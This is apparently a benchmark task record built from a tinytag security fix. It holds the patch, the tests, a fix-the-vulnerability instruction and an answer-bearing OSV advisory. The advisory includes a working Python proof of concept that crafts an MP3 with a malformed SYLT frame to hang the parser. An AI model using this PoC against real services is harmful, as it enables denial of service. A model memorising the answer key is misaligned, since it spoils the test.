@@ -1,0 +1,194 @@
+{
+  "id": "PYSEC-2026-3386",
+  "aliases": [
+    "CVE-2026-32889",
+    "GHSA-f4rq-2259-hv29"
+  ],
+  "cwes": [
+    "unknown"
+  ],
+  "severity": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:N/I:N/A:H",
+  "package": "tinytag",
+  "repo": {
+    "owner": "tinytag",
+    "name": "tinytag",
+    "url": "https://github.com/tinytag/tinytag"
+  },
+  "base_commit": "5cd321521ff097e41724b601d7e3d7adc7e53402",
+  "fix_commit": "44e496310f7ced8077e9087e3774acbaa324b18a",
+  "python_requires": ">=3.7",
+  "changed_source_files": [
+    "tinytag/tinytag.py"
+  ],
+  "changed_test_files": [
+    "tinytag/tests/samples/synced_lyrics_no_terminator_latin1.mp3",
+    "tinytag/tests/samples/synced_lyrics_no_terminator_utf16.mp3",
+    "tinytag/tests/test_all.py"
+  ],
+  "source_patch": "diff --git a/tinytag/tinytag.py b/tinytag/tinytag.py\nindex b61b62c..15ef9eb 100644\n--- a/tinytag/tinytag.py\n+++ b/tinytag/tinytag.py\n@@ -1233,6 +1233,8 @@ class _ID3(TinyTag):\n             value = self._decode_string(\n                 encoding + content[offset:end_pos]).lstrip('\\n')\n             offset = end_pos\n+            if offset + 4 > content_length:\n+                break\n             time = unpack('>I', content[offset:offset + 4])[0]\n             offset += 4\n             if found_line:\n",
+  "test_patch": "diff --git a/tinytag/tests/samples/synced_lyrics_no_terminator_latin1.mp3 b/tinytag/tests/samples/synced_lyrics_no_terminator_latin1.mp3\nnew file mode 100644\nindex 0000000..f726dfb\nBinary files /dev/null and b/tinytag/tests/samples/synced_lyrics_no_terminator_latin1.mp3 differ\ndiff --git a/tinytag/tests/samples/synced_lyrics_no_terminator_utf16.mp3 b/tinytag/tests/samples/synced_lyrics_no_terminator_utf16.mp3\nnew file mode 100644\nindex 0000000..e185b30\nBinary files /dev/null and b/tinytag/tests/samples/synced_lyrics_no_terminator_utf16.mp3 differ\ndiff --git a/tinytag/tests/test_all.py b/tinytag/tests/test_all.py\nindex 2b4136a..73ff278 100644\n--- a/tinytag/tests/test_all.py\n+++ b/tinytag/tests/test_all.py\n@@ -667,6 +667,33 @@ TEST_FILES: dict[str, ExpectedTag] = dict([\n         'duration': 0.1306122448979592,\n         'samplerate': 44100,\n     }),\n+    ('synced_lyrics_no_terminator_latin1.mp3', {\n+        'other': OtherFields({\n+            'lyrics': ['[18246:35.58]\\n[18246:35.58]\\n[18246:35.58]\\n'\n+                       '[18246:35.58]\\n[18246:35.58]\\n[18246:35.58]\\n'\n+                       '[18246:35.58]\\n[18246:35.58]\\n[18246:35.58]\\n'\n+                       '[18246:35.58]\\n[18246:35.58]\\n[18246:35.58]'],\n+        }),\n+        'filesize': 498,\n+        'bitrate': 128.0,\n+        'channels': 2,\n+        'duration': 0.026122448979591838,\n+        'samplerate': 44100,\n+    }),\n+    ('synced_lyrics_no_terminator_utf16.mp3', {\n+        'other': OtherFields({\n+            'lyrics': ['[71580:52.86]\\n[18175:35.68]\\n[18175:35.68]\\n'\n+                       '[18175:35.68]\\n[18175:35.68]\\n[18175:35.68]\\n'\n+                       '[18175:35.68]\\n[18175:35.68]\\n[18175:35.68]\\n'\n+                       '[18175:35.68]\\n[18175:35.68]\\n[18175:35.68]\\n'\n+                       '[18175:35.68]'],\n+        }),\n+        'filesize': 507,\n+        'bitrate': 128.0,\n+        'channels': 2,\n+        'duration': 0.026122448979591838,\n+        'samplerate': 44100,\n+    }),\n     ('empty.ogg', {\n         'other': OtherFields(),\n         'duration': 3.684716553287982,\n",
+  "summary": "Denial of service via non-terminating SYLT frame parsing loop in tinytag",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `tinytag` has a security vulnerability (unknown). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tinytag.tests.test_all.TestAll::test_file_reading_all",
+    "tinytag.tests.test_all.TestAll::test_file_reading_tags"
+  ],
+  "p2p_tests": [
+    "tinytag.tests.test_all.TestAll::test_binary_path_compatibility",
+    "tinytag.tests.test_all.TestAll::test_deprecations",
+    "tinytag.tests.test_all.TestAll::test_detect_magic_headers",
+    "tinytag.tests.test_all.TestAll::test_file_obj_compatibility",
+    "tinytag.tests.test_all.TestAll::test_file_reading_duration",
+    "tinytag.tests.test_all.TestAll::test_image_loading",
+    "tinytag.tests.test_all.TestAll::test_image_loading_other",
+    "tinytag.tests.test_all.TestAll::test_invalid_file",
+    "tinytag.tests.test_all.TestAll::test_mp3_utf_8_invalid_string",
+    "tinytag.tests.test_all.TestAll::test_override_encoding",
+    "tinytag.tests.test_all.TestAll::test_pathlib_compatibility",
+    "tinytag.tests.test_all.TestAll::test_show_hint_for_wrong_usage",
+    "tinytag.tests.test_all.TestAll::test_str_flat_dict",
+    "tinytag.tests.test_all.TestAll::test_str_vars",
+    "tinytag.tests.test_all.TestAll::test_unimplemented_load",
+    "tinytag.tests.test_all.TestAll::test_unsupported_extension"
+  ],
+  "test_files": [
+    "tinytag/tests/samples/synced_lyrics_no_terminator_latin1.mp3",
+    "tinytag/tests/samples/synced_lyrics_no_terminator_utf16.mp3",
+    "tinytag/tests/test_all.py"
+  ],
+  "python": "3.11",
+  "n_before_pass": 16,
+  "n_after_pass": 18,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "ast_serialize==0.13.1",
+    "astroid==4.3.4",
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "coverage==7.17.3",
+    "dill==0.4.1",
+    "freezegun==1.5.5",
+    "idna==3.20",
+    "iniconfig==2.3.1",
+    "isort==9.0.2",
+    "librt==0.16.0",
+    "mccabe==0.7.0",
+    "mock==5.2.0",
+    "mypy==2.4.1",
+    "mypy_extensions==1.2.0",
+    "nodeenv==1.12.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pathspec==1.1.1",
+    "pip==24.0",
+    "platformdirs==4.14.5",
+    "pluggy==1.7.0",
+    "pycodestyle==2.15.0",
+    "Pygments==2.21.0",
+    "pylint==4.1.3",
+    "pyright==1.1.414",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==4.0.0",
+    "PyYAML==6.0.3",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "tomlkit==0.15.2",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "wheel==0.46.3"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "PYSEC-2026-3386",
+      "summary": "Denial of service via non-terminating SYLT frame parsing loop in tinytag",
+      "details": "### Summary\n\n`tinytag` `2.2.0` allows an attacker who can supply MP3 files for parsing to trigger a non-terminating loop while the library parses an ID3v2 `SYLT` (synchronized lyrics) frame. In server-side deployments that automatically parse attacker-supplied files, a single `498`-byte MP3 can cause the parsing operation to stop making progress and remain busy until the worker or process is terminated.\n\n### Details\n\nIn tag `2.2.0` (`6f1d3060f393743c2ec34d07c0855cceed827244`), the reachable call path is:\n\n- `TinyTag.get` in [`tinytag/tinytag.py#L144-L154`](https://github.com/tinytag/tinytag/blob/6f1d3060f393743c2ec34d07c0855cceed827244/tinytag/tinytag.py#L144-L154)\n- `_load` in [`tinytag/tinytag.py#L259-L266`](https://github.com/tinytag/tinytag/blob/6f1d3060f393743c2ec34d07c0855cceed827244/tinytag/tinytag.py#L259-L266)\n- `_parse_tag` and `_parse_id3v2` in [`tinytag/tinytag.py#L1059-L1092`](https://github.com/tinytag/tinytag/blob/6f1d3060f393743c2ec34d07c0855cceed827244/tinytag/tinytag.py#L1059-L1092)\n- `_parse_frame` for `SYLT` / `SLT` in [`tinytag/tinytag.py#L1316-L1318`](https://github.com/tinytag/tinytag/blob/6f1d3060f393743c2ec34d07c0855cceed827244/tinytag/tinytag.py#L1316-L1318)\n- `_parse_synced_lyrics` and `_find_string_end_pos` in [`tinytag/tinytag.py#L1219-L1248`](https://github.com/tinytag/tinytag/blob/6f1d3060f393743c2ec34d07c0855cceed827244/tinytag/tinytag.py#L1219-L1248) and [`tinytag/tinytag.py#L1340-L1352`](https://github.com/tinytag/tinytag/blob/6f1d3060f393743c2ec34d07c0855cceed827244/tinytag/tinytag.py#L1340-L1352)\n\nThe root cause is that `_parse_synced_lyrics` assumes `_find_string_end_pos` always returns a position greater than the current `offset`. That assumption is false when no string terminator is present in the remaining frame content.\n\nFor single-byte encodings, `_find_string_end_pos` does:\n\n```python\nreturn content.find(b'\\x00', start_pos) + 1\n```\n\nIf no terminator exists, `content.find(...)` returns `-1`, so the function returns `0`. `_parse_synced_lyrics` then does `offset = end_pos`, which resets `offset` to `0` inside:\n\n```python\nwhile offset < content_length:\n    end_pos = self._find_string_end_pos(content, encoding, offset)\n    value = self._decode_string(encoding + content[offset:end_pos]).lstrip('\\n')\n    offset = end_pos\n    time = unpack('>I', content[offset:offset + 4])[0]\n```\n\nBecause `offset` is reset to `0`, the loop condition remains true and the parser stops making forward progress. The UTF-16 branch in `_find_string_end_pos` has the same shape: if no `b'\\x00\\x00'` terminator is found, it also returns `0`, so the same non-progress condition applies there.\n\n`SYLT` parsing support was introduced by commit [`4d649b9c314ada8ff8a74e0469e9aadb3acb252a`](https://github.com/tinytag/tinytag/commit/4d649b9c314ada8ff8a74e0469e9aadb3acb252a) (`ID3: Make synced lyrics available in 'other.lyrics' (LRC format) (#270)`), which first shipped in `2.2.0`. I confirmed that `2.1.2` does not contain `_parse_synced_lyrics`, so `2.2.0` is the only confirmed affected release at this time.\n\nTest environment:\n\n- MacBook Air (Apple M2), macOS `26.3` / Darwin `arm64`\n- Python `3.14.3`\n- Confirmed affected release: `tinytag 2.2.0` (`6f1d3060f393743c2ec34d07c0855cceed827244`)\n- Also reproduced on current `main` commit `1d23f6fe169c92c070a265f9108e295577141383`\n\n### PoC\n\nThe following self-contained PoC generates a malformed `SYLT` frame and passes it to `TinyTag.get`:\n\n```python\n#!/usr/bin/env python3\nimport signal\nimport struct\nimport time\nfrom io import BytesIO\n\nfrom tinytag import TinyTag\n\n\ndef create_malicious_mp3() -> bytes:\n    id3_header = b\"ID3\" + bytes([3, 0, 0])  # ID3v2.3\n    encoding = b\"\\x00\"  # ISO-8859-1\n    language = b\"eng\"\n    timestamp_format = b\"\\x02\"\n    content_type = b\"\\x01\"\n    descriptor = b\"test\\x00\"\n    lyrics_data = b\"A\" * 50  # no null terminator in the remaining SYLT payload\n    frame_content = (\n        encoding + language + timestamp_format + content_type + descriptor + lyrics_data\n    )\n    frame = b\"SYLT\" + struct.pack(\">I\", len(frame_content)) + b\"\\x00\\x00\" + frame_content\n\n    tag_size = len(frame)\n    synchsafe = bytearray(4)\n    n = tag_size\n    for i in range(3, -1, -1):\n        synchsafe[i] = n & 0x7F\n        n >>= 7\n\n    return (\n        id3_header\n        + bytes(synchsafe)\n        + frame\n        + b\"\\xff\\xfb\\x90\\x00\"\n        + b\"\\x00\" * 413\n    )\n\n\ndef timeout_handler(signum, frame) -> None:\n    print(\"CONFIRMED: parsing did not finish within 10.0s; external interruption was required\")\n    raise SystemExit(1)\n\n\nsignal.signal(signal.SIGALRM, timeout_handler)\nsignal.alarm(10)\nstart = time.time()\n\ntry:\n    TinyTag.get(file_obj=BytesIO(create_malicious_mp3()), filename=\"poc.mp3\")\n    signal.alarm(0)\n    print(f\"Unexpectedly completed in {time.time() - start:.3f}s\")\nexcept SystemExit:\n    raise\nexcept Exception as exc:\n    signal.alarm(0)\n    print(f\"Unexpected exception before timeout: {type(exc).__name__}: {exc}\")\n```\n\nObserved output on `2.2.0` in the environment above:\n\n```text\nCONFIRMED: parsing did not finish within 10.0s; external interruption was required\n```\n\n### Impact\n\nAn attacker who can supply MP3 files for parsing can cause tinytag to enter a non-terminating loop in its own parser. This is a library-level availability issue in the documented parsing path.\n\nIn server-side processing of attacker-supplied files, a single request can tie up a worker or process that performs metadata extraction. In local or desktop integrations, opening a malicious file can hang the parsing task until it is interrupted.\n\n### Patches\n\nFixed in the following commits:\n\n- https://github.com/tinytag/tinytag/commit/5cd321521ff097e41724b601d7e3d7adc7e53402\n- https://github.com/tinytag/tinytag/commit/44e496310f7ced8077e9087e3774acbaa324b18a",
+      "aliases": [
+        "CVE-2026-32889",
+        "GHSA-f4rq-2259-hv29"
+      ],
+      "published": "2026-07-13T14:36:43.859722Z",
+      "modified": "2026-07-13T16:32:47.106042523Z",
+      "severity": null,
+      "cwe_ids": [],
+      "affected": [
+        {
+          "package": "tinytag",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "2.2.1"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/tinytag/tinytag/security/advisories/GHSA-f4rq-2259-hv29"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-32889"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/tinytag/tinytag/commit/44e496310f7ced8077e9087e3774acbaa324b18a"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/tinytag/tinytag/commit/4d649b9c314ada8ff8a74e0469e9aadb3acb252a"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/tinytag/tinytag/commit/5cd321521ff097e41724b601d7e3d7adc7e53402"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/tinytag/tinytag"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://pypi.org/project/tinytag"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://github.com/advisories/GHSA-f4rq-2259-hv29"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-3386",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "44e496310f7ced8077e9087e3774acbaa324b18a",
+      "authored_at": "2026-03-14T00:16:30+02:00",
+      "committed_at": "2026-03-14T22:47:47+02:00",
+      "message": "ID3: Bail out if SYLT offset exceeds content length\n\nAllows us to return all data parsed up to that point instead of\nthrowing an exception.",
+      "url": "https://github.com/tinytag/tinytag/commit/44e496310f7ced8077e9087e3774acbaa324b18a"
+    },
+    "pull_requests": [],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-14T11:43:10+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
